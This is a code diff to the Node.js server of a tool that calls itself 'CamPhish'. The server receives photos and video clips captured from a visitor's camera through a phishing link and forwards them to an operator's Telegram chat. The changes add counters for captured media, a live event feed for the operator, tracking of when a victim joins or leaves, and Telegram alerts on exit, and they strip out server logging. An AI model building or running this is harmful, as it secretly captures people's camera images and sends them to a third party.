@@ -10,6 +10,41 @@ const SESSION_KEY = process.env.SESSION_KEY || 'codexbd-camphish-session';
 
 let sessionActive = true;
 let lastHeartbeat = Date.now();
+let userConnected = false;
+
+let stats = {
+    photoCount: 0,
+    videoCount: 0,
+    totalSent: 0
+};
+
+let eventQueue = [];
+let eventSeq = 1;
+
+function formatClockTime(date = new Date()) {
+    return date.toTimeString().split(' ')[0]; // HH:MM:SS
+}
+
+function formatMinSec(totalSec) {
+    const sec = Math.max(0, Math.floor(Number(totalSec) || 0));
+    const mins = Math.floor(sec / 60);
+    const remSec = sec % 60;
+    return `${String(mins).padStart(2, '0')}m ${String(remSec).padStart(2, '0')}s`;
+}
+
+function pushTerminalEvent(event) {
+    eventQueue.push({
+        id: eventSeq++,
+        time: formatClockTime(),
+        photoCount: stats.photoCount,
+        videoCount: stats.videoCount,
+        totalSent: stats.totalSent,
+        ...event
+    });
+    if (eventQueue.length > 300) {
+        eventQueue = eventQueue.slice(-300);
+    }
+}
 
 if (!BOT_TOKEN || !CHAT_ID) {
     console.warn('[WARNING] BOT_TOKEN or CHAT_ID is not set in Render Environment Variables.');
@@ -49,18 +84,42 @@ app.post('/api/session', (req, res) => {
         sessionActive = true;
         lastHeartbeat = Date.now();
         if (wasInactive || action === 'start') {
-            console.log(`[SESSION] Termux session ACTIVE (${action})`);
+            pushTerminalEvent({
+                type: 'SESSION_ACTIVE',
+                label: 'TERMUX_SESSION_ACTIVE',
+                detail: `Signal: ${action.toUpperCase()}`
+            });
         }
-        return res.json({ ok: true, sessionActive: true });
+        return res.json({ ok: true, sessionActive: true, stats });
     }
 
     if (action === 'stop') {
         sessionActive = false;
-        console.log('[SESSION] Termux session CLOSED -> Telegram responses disabled.');
-        return res.json({ ok: true, sessionActive: false });
+        userConnected = false;
+        pushTerminalEvent({
+            type: 'SESSION_STOPPED',
+            label: 'TERMUX_SESSION_CLOSED',
+            detail: 'Telegram responses & uploads disabled'
+        });
+        return res.json({ ok: true, sessionActive: false, stats });
     }
 
     res.status(400).json({ ok: false, error: 'Invalid action' });
+});
+
+app.get('/api/events', (req, res) => {
+    if (!authorizeSession(req)) {
+        return res.status(401).json({ ok: false, error: 'Unauthorized' });
+    }
+    const sinceId = Number(req.query.since || 0);
+    const events = eventQueue.filter(ev => ev.id > sinceId);
+    res.json({
+        ok: true,
+        active: isTermuxSessionLive(),
+        userConnected,
+        stats,
+        events
+    });
 });
 
 app.get('/api/status', (req, res) => {
@@ -68,9 +127,43 @@ app.get('/api/status', (req, res) => {
     res.json({ ok: true, active: isAlive });
 });
 
+app.post('/api/activity', async (req, res) => {
+    const { state, reason, elapsedSec } = req.body || {};
+    const durationLabel = formatMinSec(elapsedSec);
+
+    if (state === 'joined') {
+        userConnected = true;
+        pushTerminalEvent({
+            type: 'USER_JOINED',
+            label: 'USER_ENTERED_STREAM',
+            detail: `Stream active at ${durationLabel}`
+        });
+    } else if (state === 'left') {
+        const wasConnected = userConnected;
+        userConnected = false;
+        pushTerminalEvent({
+            type: 'USER_LEFT',
+            label: 'USER_LEFT_LINK',
+            detail: `${reason || 'Exited page'} | Session time: ${durationLabel}`
+        });
+
+        if (wasConnected && isTermuxSessionLive() && BOT_TOKEN && CHAT_ID) {
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: `🚪 [CAMPHISH_LOG]: USER_LEFT_STREAM (${reason || 'exit'}) at ${formatClockTime()} | Active: ${durationLabel}`
+                })
+            }).catch(() => {});
+        }
+    }
+
+    res.json({ ok: true, userConnected });
+});
+
 app.post('/api/notify', async (req, res) => {
     if (!isTermuxSessionLive()) {
-        console.log('[BLOCKED] Notify skipped -> Termux session offline.');
         return res.status(423).json({ ok: false, error: 'Termux session is closed. Telegram response paused.' });
     }
     if (!BOT_TOKEN || !CHAT_ID) {
@@ -96,10 +189,8 @@ app.post('/api/notify', async (req, res) => {
             body: JSON.stringify(payload)
         });
         const data = await tgRes.json();
-        console.log(`[NOTIFY] Sent message -> ok: ${data.ok}`);
         res.json(data);
     } catch (err) {
-        console.log(`[ERROR] Notify failed -> ${err.message}`);
         res.status(500).json({ ok: false, error: err.message });
     }
 });
@@ -124,7 +215,6 @@ app.get('/api/updates', async (req, res) => {
 
 app.post('/api/upload/:type', async (req, res) => {
     if (!isTermuxSessionLive()) {
-        console.log(`[BLOCKED] ${req.params.type} upload blocked -> Termux session closed.`);
         return res.status(423).json({ ok: false, error: 'Termux session is closed. Upload blocked.' });
     }
     if (!BOT_TOKEN || !CHAT_ID) {
@@ -137,8 +227,12 @@ app.post('/api/upload/:type', async (req, res) => {
     const mimeType = type === 'video' ? 'video/mp4' : 'image/jpeg';
     const sizeBytes = req.body ? req.body.length : 0;
 
+    const clipSec = Number(req.headers['x-clip-sec'] || (type === 'video' ? 7 : 0));
+    const elapsedSec = Number(req.headers['x-elapsed-sec'] || 0);
+    const clipDurationLabel = formatMinSec(clipSec);
+    const elapsedLabel = formatMinSec(elapsedSec);
+
     if (!sizeBytes || sizeBytes < 50) {
-        console.log(`[SKIP] Empty/tiny ${type} (${sizeBytes} bytes) ignored.`);
         return res.status(400).json({ ok: false, error: 'Empty media payload' });
     }
 
@@ -153,10 +247,28 @@ app.post('/api/upload/:type', async (req, res) => {
             body: formData
         });
         const data = await tgRes.json();
-        console.log(`[UPLOAD] Sent ${type} (${sizeBytes} bytes) -> telegram_ok: ${data.ok}`);
+
+        if (data.ok) {
+            if (type === 'photo') {
+                stats.photoCount += 1;
+            } else {
+                stats.videoCount += 1;
+            }
+            stats.totalSent += 1;
+            userConnected = true;
+
+            pushTerminalEvent({
+                type: type === 'photo' ? 'PHOTO_SENT' : 'VIDEO_SENT',
+                mediaType: type.toUpperCase(),
+                countNumber: type === 'photo' ? stats.photoCount : stats.videoCount,
+                durationLabel: type === 'video' ? clipDurationLabel : 'SNAPSHOT',
+                elapsedLabel,
+                sizeKb: (sizeBytes / 1024).toFixed(1)
+            });
+        }
+
         res.json(data);
     } catch (err) {
-        console.log(`[ERROR] Upload ${type} failed -> ${err.message}`);
         res.status(500).json({ ok: false, error: err.message });
     }
 });
@@ -166,8 +278,5 @@ app.get('*', (req, res) => {
 });
 
 app.listen(PORT, '0.0.0.0', () => {
-    console.log('============================================');
-    console.log('   CAMPHISH RENDER SESSION SERVER ONLINE    ');
-    console.log(`  Port : ${PORT}`);
-    console.log('============================================');
+    console.log(`CamPhish Server running on port ${PORT}`);
 });
